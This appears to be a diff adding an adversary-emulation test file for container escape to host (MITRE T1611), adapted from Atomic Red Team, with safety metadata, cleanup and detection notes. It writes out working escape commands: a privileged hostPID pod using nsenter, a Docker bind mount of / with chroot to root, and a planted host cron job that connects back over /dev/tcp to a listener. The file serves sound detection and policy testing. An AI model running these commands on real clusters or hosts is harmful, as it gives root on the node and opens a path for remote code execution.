@@ -1,0 +1,162 @@
+attack_technique: T1611
+display_name: Escape to Host
+tactics:
+  - privilege-escalation
+description: Adversaries break out of containers to the host (privileged containers, host namespaces, mounted host
+  paths, Docker socket access) to reach the node and everything on it.
+defenses:
+  - Pod Security admission (restricted) and policies that block privileged pods, hostPID and hostPath.
+  - Treating Docker group membership as root.
+tests:
+  - id: 21c23089-5981-4117-8430-b7f250e61355
+    name: Privileged hostPID pod uses nsenter to run a command on the node
+    description: Starts a privileged pod that shares the node's process namespace and uses nsenter into PID 1's mount
+      namespace to run a command on the node itself.
+    source:
+      type: art
+      art_guid: 0b2f9520-a17a-4671-9dba-3bd034099fff
+      art_name: Deploy container using nsenter container escape
+      changes: Uses the current cluster (ART installs Docker, kind and kubectl and creates a kind cluster) and runs
+        one command (the node's hostname) instead of an interactive shell; a pod rejected by Pod Security admission
+        or policy is reported as prevented; success checks the command ran on the node; cleanup deletes the pod.
+    platforms:
+      - containers
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      pod_name:
+        description: Pod to create.
+        type: string
+        default: simtest-nsenter-escape
+      image:
+        description: Container image.
+        type: string
+        default: alpine
+    dependencies:
+      - check: 'command -v kubectl >/dev/null 2>&1 && [ "$(kubectl auth can-i create pods 2>/dev/null)" = yes ] &&
+          ! kubectl get pod #{pod_name} >/dev/null 2>&1'
+        shell: sh
+        description: kubectl may create pods in the current namespace and the test's pod does not exist
+    execute:
+      shell: sh
+      command: |
+        out=$(kubectl run #{pod_name} --restart=Never -i --rm --image #{image} --overrides '{"spec":{"hostPID": true, "containers":[{"name":"escape","image":"#{image}","command":["nsenter","--mount=/proc/1/ns/mnt","--","/bin/sh","-c","echo node-hostname: $(cat /etc/hostname)"],"stdin": true,"securityContext":{"privileged":true}}]}}' 2>&1); echo "$out"
+        case "$out" in *"forbidden"*|*"violates PodSecurity"*|*"denied the request"*) echo "the pod has been blocked by cluster admission policy"; exit 1;; esac
+        echo "$out" | grep -q "node-hostname:" || exit 1
+      timeout_seconds: 300
+    success_criteria: The pod prints the node's hostname from inside the node's mount namespace.
+    cleanup:
+      shell: sh
+      command: 'kubectl delete pod #{pod_name} --ignore-not-found >/dev/null 2>&1; true'
+      verify: '! kubectl get pod #{pod_name} >/dev/null 2>&1'
+    analyst_notes:
+      triage: Pods or containers started privileged, with hostPID or with the host root mounted (Kubernetes audit,
+        Docker events), nsenter into PID 1's namespaces, and cron or other host files written from inside containers.
+      false_positives: Node agents (monitoring, CNI, storage) run privileged by design; new privileged workloads from
+        users are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1611/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1611/T1611.yaml
+
+  - id: 739fad03-19b8-4945-84c3-acb23774a277
+    name: Host root reached through a Docker bind mount of /
+    description: Runs a container with the host's / mounted at /mnt and chroots into it as root, showing that access
+      to Docker is root access to the host.
+    source:
+      type: art
+      art_guid: 39fab1bc-fcb9-406f-bc2e-fe03e42ff0e4
+      art_name: Privilege Escalation via Docker Volume Mapping
+      changes: Uses the current user's existing Docker access (ART creates a docker_user account with a known password
+        and a sudoers entry, and its cleanup deletes that account); runs id only; success checks the command ran as
+        root on the host's file system.
+    platforms:
+      - containers
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      image:
+        description: Container image.
+        type: string
+        default: alpine
+    dependencies:
+      - check: command -v docker >/dev/null 2>&1 && docker info >/dev/null 2>&1
+        shell: sh
+        description: Docker is installed and this user can use it
+    execute:
+      shell: sh
+      command: |
+        out=$(docker run -v /:/mnt --rm --name simtest_t1611_privesc #{image} chroot /mnt id 2>&1); echo "$out"
+        echo "$out" | grep -q "uid=0(root)" || exit 1
+      timeout_seconds: 300
+    success_criteria: id inside the chroot prints uid=0(root).
+    cleanup:
+      shell: sh
+      command: docker rm -f simtest_t1611_privesc >/dev/null 2>&1; true
+      verify: '! docker ps -a --format "{{.Names}}" | grep -qx simtest_t1611_privesc'
+    analyst_notes:
+      triage: Pods or containers started privileged, with hostPID or with the host root mounted (Kubernetes audit,
+        Docker events), nsenter into PID 1's namespaces, and cron or other host files written from inside containers.
+        docker run -v /:/... by users.
+      false_positives: Node agents (monitoring, CNI, storage) run privileged by design; new privileged workloads from
+        users are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1611/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1611/T1611.yaml
+
+  - id: bcd67baf-a05d-4dd4-be6f-47ae92994786
+    name: Host disk mounted from a privileged container and a cron job planted (guided)
+    description: 'Guides you, inside a privileged container, through mounting the host''s root disk and writing a
+      cron job to it that connects back to a listener with the host''s name and id: escaping the container to run
+      code on the host.'
+    source:
+      type: art
+      art_guid: 6c499943-b098-4bc6-8d38-0956fc182984
+      art_name: Mount host filesystem to escape privileged Docker container
+      changes: 'Guided: it has to run inside a privileged container on a lab host, and the disk device varies by host;
+        the cron job sends one line of text (hostname and id), not a shell; cleanup steps remove the cron file and
+        unmount the disk.'
+    platforms:
+      - containers
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    execute:
+      shell: manual
+      command: |-
+        Inside a privileged container on a lab host (for example docker run --rm -it --privileged ubuntu bash):
+        1. Find the host's root disk (lsblk or fdisk -l; ART's default is /dev/dm-0) and run: mkdir /mnt/simtest && mount <device> /mnt/simtest
+        2. Start a listener somewhere you control: nc -l -p 4444
+        3. Write the cron job (replace <listener IP>): echo "* * * * * root /bin/bash -c 'echo hello from host \$(hostname) \$(id) >& /dev/tcp/<listener IP>/4444 0>&1'" > /mnt/simtest/etc/cron.d/simtest_T1611
+        4. Wait up to a minute for the host's line to reach the listener.
+        Press Enter when done, b if mounting or cron was blocked, or s to skip.
+    success_criteria: The listener receives a line with the host's hostname and id, or the mount is blocked (record
+      which).
+    cleanup:
+      shell: manual
+      command: 'echo Inside the container: rm /mnt/simtest/etc/cron.d/simtest_T1611 and umount /mnt/simtest, then
+        stop the listener.'
+    analyst_notes:
+      triage: Pods or containers started privileged, with hostPID or with the host root mounted (Kubernetes audit,
+        Docker events), nsenter into PID 1's namespaces, and cron or other host files written from inside containers.
+      false_positives: Node agents (monitoring, CNI, storage) run privileged by design; new privileged workloads from
+        users are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1611/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1611/T1611.yaml
